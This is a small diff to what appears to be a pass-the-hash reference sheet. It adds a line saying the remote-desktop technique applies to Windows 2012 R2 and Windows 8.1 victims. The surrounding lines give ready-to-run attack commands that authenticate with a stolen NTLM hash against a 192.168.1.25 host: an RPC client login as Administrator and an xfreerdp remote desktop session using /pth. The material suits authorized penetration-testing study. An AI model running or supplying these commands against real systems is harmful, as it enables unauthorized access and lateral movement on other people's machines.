@@ -53,6 +53,7 @@ Other examples
 * `pth-rpcclient -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25`
 
 Remote desktop using hash
+For Windows 2012 R2 and Windows 8.1 victim
 * apt-get update
 * apt-get install freerdp-x11
 * `xfreerpd /u:richard /d:workgroup /pth:C0F2E311D3F450A7FF2571BB59FBEDE5 /v:192.168.1.25`
